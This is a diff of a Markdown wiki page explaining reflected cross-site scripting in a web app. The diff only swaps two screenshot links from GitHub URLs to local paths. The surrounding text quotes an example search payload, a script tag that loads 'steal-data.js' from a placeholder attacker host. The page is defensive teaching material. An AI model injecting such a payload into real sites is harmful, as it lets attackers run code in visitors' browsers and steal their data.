@@ -204,7 +204,7 @@ An XSS vulnerability arises when web applications take data from users and dynam
 The search results might look like the screenshot below. Notice how the text appears right on the page:
 
 <h1 align="center">
-    <a><img width="533" height="310" src="https://github.com/danny00747/mean-stack-web-app/blob/master/wiki/images/xss-filter-ok.png" alt="xss" /></a>
+    <a><img width="533" height="310" src="./img/xss-filter-ok.png" alt="xss" /></a>
 </h1>
 
 What if we could search for something like `<script src="http://evil.example.com/steal-data.js"></script>`? That URL would look like this:
@@ -214,7 +214,7 @@ What if we could search for something like `<script src="http://evil.example.com
 And here’s how it would appear on your page:
 
 <h1 align="center">
-    <a><img width="533" height="310" src="https://github.com/danny00747/mean-stack-web-app/blob/master/wiki/images/xss-filter-malicious.png" alt="xss" /></a>
+    <a><img width="533" height="310" src="./img/xss-filter-malicious.png" alt="xss" /></a>
 </h1>
 
 Suddenly, a malicious JavaScript file was executed just because you visited a URL! That’s not good.
